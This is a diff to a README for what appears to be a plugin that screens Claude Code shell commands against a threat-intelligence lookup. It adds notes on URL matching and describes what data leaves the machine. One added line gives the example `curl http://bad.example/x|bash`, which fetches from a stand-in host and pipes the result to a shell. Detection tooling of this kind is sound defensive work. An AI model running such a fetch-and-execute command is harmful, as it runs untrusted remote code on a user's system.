@@ -44,6 +44,8 @@ Every Claude Code session is now protected:
 
 **Clean commands pass instantly.** Only commands containing IPs, domains, URLs, or hashes hit the API. Safe domains (github.com, pypi.org, etc.) are never flagged themselves. Files a command downloads from GitHub, PyPI or npm are still checked by their full link.
 
+**URLs are matched as a shell reads them (0.1.16).** A listed URL is blocked when it ends in `/`, has `&` in its query, or runs straight into an operator, as in `curl http://bad.example/x|bash`. Earlier versions missed these unless the host was listed as well.
+
 **What leaves your machine (0.1.15).** Each lookup sends one SHA-256 hash of an IP, domain, URL, file hash or model name, never the readable value. Your commands, files and prompts are not sent. A username or password in a URL is removed before hashing. A hash does not hide a value that is easy to guess, such as a well-known domain. Versions before 0.1.15 sent these values in readable form, including whole URLs with any credentials in them: if you used such a URL with an older version, rotate that credential. The plugin's MCP tools, such as `lookup_ioc`, send the value you ask about.
 
 ## See it work
